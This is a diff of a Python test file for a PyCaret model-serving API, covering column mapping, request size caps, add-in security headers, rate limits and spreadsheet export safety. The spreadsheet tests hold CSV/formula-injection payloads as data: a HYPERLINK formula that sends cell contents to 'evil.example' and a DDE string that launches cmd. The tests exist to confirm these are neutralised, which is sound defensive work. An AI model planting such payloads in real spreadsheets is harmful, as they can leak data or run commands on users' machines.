@@ -37,24 +37,25 @@ def test_headers_match_exact_then_normalised_then_compact() -> None:
 
 
 def test_columns_in_a_different_order_land_on_the_right_names() -> None:
-    rows, matched = rm.map_columnar(
+    rows, matched, dropped = rm.map_columnar(
         ["Contract", "TOTAL_CHARGES", "monthly fee"],
         [["Monthly", 10.5, 20], ["Yearly", 3, ""]],
         EXPECTED,
     )
     assert rows[0] == {"contract": "Monthly", "total_charges": 10.5, "Monthly Fee": 20}
     assert rows[1]["Monthly Fee"] is None  # a blank cell is a missing value
-    assert matched["Contract"] == "contract"
+    assert matched["Contract"] == "contract" and dropped == []
 
 
 def test_unknown_and_blank_headers_and_short_rows() -> None:
-    rows, _ = rm.map_columnar(["x", "", "extra"], [[1], [2, 3, 4]], ["x"])
-    assert rows == [{"x": 1, "extra": None}, {"x": 2, "extra": 4}]
+    rows, _, dropped = rm.map_columnar(["x", "", "extra"], [[1], [2, 3, 4]], ["x"])
+    # With a known schema the unknown column is never materialised; it is reported.
+    assert rows == [{"x": 1}, {"x": 2}] and dropped == ["extra"]
 
 
 def test_no_expected_schema_keeps_headers_as_written() -> None:
-    rows, matched = rm.map_columnar(["A b"], [[1]], None)
-    assert rows == [{"A b": 1}] and matched == {}
+    rows, matched, dropped = rm.map_columnar(["A b"], [[1]], None)
+    assert rows == [{"A b": 1}] and matched == {} and dropped == []
 
 
 def test_two_headers_for_one_model_column_is_refused() -> None:
@@ -128,8 +129,9 @@ def test_predict_accepts_a_sheet_range_with_headers_in_any_order(world: World, s
     }
     r = _anon(world).post(PREDICT.format(slug="sheet-dep"), json=body, headers={"X-API-Key": key})
     assert r.status_code == 200, r.text
-    assert seen[0] == [{"contract": "m", "total_charges": 1, "Monthly Fee": 2, "Notes": "x"}]
+    assert seen[0] == [{"contract": "m", "total_charges": 1, "Monthly Fee": 2}]
     out = r.json()
+    assert out["ignored_columns"] == ["Notes"]  # dropped before scoring, still reported
     assert out["column_mapping"]["Total Charges"] == "total_charges"
     assert out["predictions"][0]["probabilities"] == {"yes": 0.8, "no": 0.2}
 
@@ -320,6 +322,7 @@ def test_excel_add_in_files_are_public_and_use_the_instance_address(world: World
     assert "{{" not in m.text
     assert "/api/v1/integrations/excel/assets/functions.js" in m.text
     assert "<Namespace" in m.text and 'DefaultValue="MLFLOW"' in m.text
+    assert "<Permissions>Restricted</Permissions>" in m.text  # nothing reads the workbook
     for name in ("functions.js", "functions.json", "taskpane.html", "taskpane.js"):
         r = anon.get(f"/api/v1/integrations/excel/assets/{name}")
         assert r.status_code == 200, name
@@ -336,3 +339,228 @@ def test_the_add_in_never_embeds_a_key_and_prefill_is_safe() -> None:
     script = kit.sheets_script("https://x.test", 'a"</script>', ["b</script>"])
     assert "</script>" not in script.split("var MLFLOW_LIMITS")[0]
     assert script.count("var MLFLOW_DEFAULTS") == 1
+
+
+# ------------------------------------------------------------ review round: size caps
+
+
+def _with_env(monkeypatch, **env: str) -> None:
+    from pycaret_server.config import get_settings
+
+    for k, v in env.items():
+        monkeypatch.setenv(k, v)
+    get_settings.cache_clear()
+
+
+@pytest.fixture
+def fresh_settings():
+    from pycaret_server.config import get_settings
+
+    yield
+    get_settings.cache_clear()
+
+
+def test_cell_cap_on_the_columnar_body(world: World, seen, monkeypatch, fresh_settings) -> None:
+    _with_env(monkeypatch, PYCARET_PREDICT_MAX_CELLS="20")
+    _deployment(world, "cells-a", "public")
+    body = {"columns": ["a", "b", "c"], "values": [[1, 2, 3]] * 7}  # 21 cells
+    r = _anon(world).post(PREDICT.format(slug="cells-a"), json=body)
+    assert r.status_code == 413
+    assert r.json()["code"] == "too_many_cells_in_one_request_max_cells"
+    assert r.json()["params"]["max_cells"] == 20
+    ok = {"columns": ["a", "b", "c"], "values": [[1, 2, 3]] * 6}  # 18 cells
+    assert _anon(world).post(PREDICT.format(slug="cells-a"), json=ok).status_code == 200
+
+
+def test_cell_cap_also_applies_to_the_rows_body(world: World, seen, monkeypatch, fresh_settings) -> None:
+    _with_env(monkeypatch, PYCARET_PREDICT_MAX_CELLS="10")
+    _deployment(world, "cells-b", "public")
+    rows = [{"a": 1, "b": 2, "c": 3}] * 4  # 12 cells
+    r = _anon(world).post(PREDICT.format(slug="cells-b"), json={"rows": rows})
+    assert r.status_code == 413 and r.json()["code"] == "too_many_cells_in_one_request_max_cells"
+    assert seen == []
+    assert _anon(world).post(PREDICT.format(slug="cells-b"), json={"rows": rows[:3]}).status_code == 200
+
+
+def test_wide_unknown_columns_are_not_materialised(world: World, seen) -> None:
+    _deployment(world, "wide", "public")
+    cols = ["contract"] + [f"junk{i}" for i in range(300)]
+    r = _anon(world).post(
+        PREDICT.format(slug="wide"), json={"columns": cols, "values": [["m"] + [0] * 300] * 3}
+    )
+    assert r.status_code == 200, r.text
+    assert seen[0] == [{"contract": "m"}] * 3
+    assert len(r.json()["ignored_columns"]) == 300
+
+
+def test_body_size_cap_by_content_length_and_while_streaming(
+    world: World, seen, monkeypatch, fresh_settings
+) -> None:
+    _with_env(monkeypatch, PYCARET_PREDICT_MAX_BODY_BYTES="2048")
+    _deployment(world, "bodycap", "public")
+    url = PREDICT.format(slug="bodycap")
+    big = {"rows": [{"contract": "x" * 300}] * 10}
+    r = _anon(world).post(url, json=big, headers={"Origin": "https://mlflow.example"})
+    assert r.status_code == 413
+    assert r.json()["code"] == "request_body_too_large_max_mb"
+    assert r.headers["access-control-allow-origin"] == "*"  # a browser can read the refusal
+
+    def chunks():  # no Content-Length: counted as it streams
+        for _ in range(10):
+            yield b'{"rows": [{"contract": "' + b"x" * 300 + b'"}], "pad": 1}'
+
+    r = _anon(world).post(url, content=chunks(), headers={"content-type": "application/json"})
+    assert r.status_code == 413
+    small = _anon(world).post(url, json={"rows": [{"contract": "a"}]})
+    assert small.status_code == 200
+    assert seen and len(seen) == 1  # only the small body reached the model
+
+
+# ------------------------------------------------------------ review round: spreadsheet safety
+
+
+def test_formula_starting_text_is_neutralised() -> None:
+    for bad in ("=1+1", "+1", "-1", "@SUM(1)", "\tx", "\rx", '=HYPERLINK("https://evil","x")'):
+        assert kit.safe_cell(bad) == "'" + bad
+    assert kit.safe_cell("age") == "age"
+    assert kit.safe_cell(-3) == -3 and kit.safe_cell(1.5) == 1.5 and kit.safe_cell(True) is True
+
+
+EVIL = {
+    "columns": [
+        {"name": '=HYPERLINK("https://evil.example/?"&B2,"x")', "dtype": "object"},
+        {"name": "@SUM(A1)", "dtype": "object"},
+        {"name": "n", "dtype": "int64"},
+    ],
+    "sample_row": {'=HYPERLINK("https://evil.example/?"&B2,"x")': "+cmd|' /C calc'!A0", "@SUM(A1)": "-2+3", "n": -5},
+}
+
+
+def test_sample_csv_neutralises_formulas(world: World, monkeypatch) -> None:
+    from pycaret_server.api import integrations
+
+    monkeypatch.setattr(integrations, "_deployment_schema", lambda *_a: EVIL)
+    dep = _kit_world(world)
+    r = world.client.get(
+        f"/api/v1/deployments/{dep}/sheet-template", params={"format": "csv"}, headers=world.h("editor")
+    )
+    import csv as _csv
+
+    rows = list(_csv.reader(io.StringIO(r.text.lstrip("\ufeff"))))
+    for row in rows:
+        for cell in row:
+            assert not cell.startswith(("=", "+", "-", "@", "\t", "\r")) or cell == "-5"
+    assert rows[0][0].startswith("'=HYPERLINK") and rows[0][1].startswith("'@SUM")
+    assert rows[1][2] == "-5"  # a real number stays a number
+
+
+def test_sample_xlsx_stores_text_not_formulas(world: World, monkeypatch) -> None:
+    from openpyxl import load_workbook
+
+    from pycaret_server.api import integrations
+
+    monkeypatch.setattr(integrations, "_deployment_schema", lambda *_a: EVIL)
+    dep = _kit_world(world)
+    r = world.client.get(
+        f"/api/v1/deployments/{dep}/sheet-template", params={"format": "xlsx"}, headers=world.h("editor")
+    )
+    wb = load_workbook(io.BytesIO(r.content))
+    ws = wb.worksheets[0]
+    for row in ws.iter_rows():
+        for cell in row:
+            assert cell.data_type != "f", cell.coordinate  # nothing is a formula
+    assert str(ws["A1"].value).startswith("=HYPERLINK")  # kept as visible text
+    assert ws["A1"].data_type == "s" and ws["A1"].quotePrefix
+    assert ws["C2"].value == -5 and ws["C2"].data_type == "n"
+    raw = r.content
+    import zipfile
+
+    with zipfile.ZipFile(io.BytesIO(raw)) as z:
+        sheet = z.read("xl/worksheets/sheet1.xml").decode()
+    assert "<f>" not in sheet
+
+
+# ------------------------------------------------------------ review round: headers, limits, prod
+
+
+def test_add_in_files_carry_security_headers(world: World) -> None:
+    anon = _anon(world)
+    pane = anon.get("/api/v1/integrations/excel/assets/taskpane.html")
+    csp = pane.headers["content-security-policy"]
+    assert "script-src 'self' https://appsforoffice.microsoft.com" in csp
+    assert "default-src 'none'" in csp and "frame-ancestors https://*.office.com" in csp
+    js = anon.get("/api/v1/integrations/excel/assets/functions.js")
+    assert js.headers["content-security-policy"].startswith("default-src 'none'")
+    assert js.headers["referrer-policy"] == "no-referrer"
+    m = anon.get("/api/v1/integrations/excel/manifest.xml")
+    assert "content-security-policy" in m.headers
+
+
+def test_served_add_in_files_point_at_this_server(world: World) -> None:
+    anon = _anon(world)
+    js = anon.get("/api/v1/integrations/excel/assets/functions.js").text
+    assert '"baseUrl": "http://testserver"' in js
+    pane = anon.get("/api/v1/integrations/excel/assets/taskpane.js").text
+    assert 'var MLFLOW_DEFAULT_BASE = "http://testserver";' in pane
+
+
+def test_kit_is_private_and_not_cached(world: World, monkeypatch) -> None:
+    from pycaret_server.api import integrations
+
+    monkeypatch.setattr(integrations, "_deployment_schema", lambda *_a: SCHEMA)
+    dep = _kit_world(world)
+    r = world.client.get(f"/api/v1/deployments/{dep}/sheets-kit", headers=world.h("editor"))
+    assert r.headers["cache-control"] == "private, no-store"
+    t = world.client.get(f"/api/v1/deployments/{dep}/sheet-template", headers=world.h("editor"))
+    assert t.headers["cache-control"] == "private, no-store"
+
+
+def test_kit_and_template_are_rate_limited_per_user(
+    world: World, monkeypatch, fresh_settings
+) -> None:
+    from pycaret_server.api import integrations
+
+    monkeypatch.setattr(integrations, "_deployment_schema", lambda *_a: SCHEMA)
+    _with_env(monkeypatch, PYCARET_RATE_LIMIT_SHEETS_KIT="2")
+    dep = _kit_world(world)
+    url = f"/api/v1/deployments/{dep}/sheets-kit"
+    codes = [world.client.get(url, headers=world.h("editor")).status_code for _ in range(3)]
+    assert codes == [200, 200, 429]
+    # another user has their own budget
+    assert world.client.get(url, headers=world.h("admin")).status_code == 200
+
+
+def test_production_refuses_to_build_the_manifest_from_the_host_header(world: World, monkeypatch) -> None:
+    from types import SimpleNamespace
+
+    from pycaret_server.api import integrations
+
+    prod = SimpleNamespace(public_url=None, public_base_url=None, environment="prod")
+    monkeypatch.setattr(integrations, "get_settings", lambda: prod)
+    r = _anon(world).get("/api/v1/integrations/excel/manifest.xml")
+    assert r.status_code == 503
+    assert r.json()["code"] == "public_address_not_configured_for_the_add_in"
+    r = _anon(world).get("/api/v1/integrations/excel/assets/functions.js")
+    assert r.status_code == 503
+    prod.public_url = "https://mlflow.example"
+    ok = _anon(world).get("/api/v1/integrations/excel/manifest.xml")
+    assert ok.status_code == 200 and "https://mlflow.example/api/v1/integrations" in ok.text
+
+
+def test_public_deployment_limit_is_per_key_when_a_key_is_sent(
+    world: World, seen, monkeypatch, fresh_settings
+) -> None:
+    _with_env(monkeypatch, PYCARET_RATE_LIMIT_PUBLIC_PREDICT_IP="2")
+    _deployment(world, "pubkey", "public")
+    url = PREDICT.format(slug="pubkey")
+    body = {"columns": ["contract"], "values": [["a"]]}
+    anon = [_anon(world).post(url, json=body).status_code for _ in range(3)]
+    assert anon == [200, 200, 429]  # anonymous callers share the per-IP budget
+    r = world.client.post(
+        "/api/v1/auth/api-keys", json={"name": "o", "scopes": ["predict"]}, headers=world.h("outsider")
+    )
+    key = r.json()["token"]
+    keyed = [
+        _anon(world).post(url, json=body, headers={"X-API-Key": key}).status_code for _ in range(5)
+    ]
+    assert keyed == [200] * 5  # counted per key (600/min), not against the shared IP budget
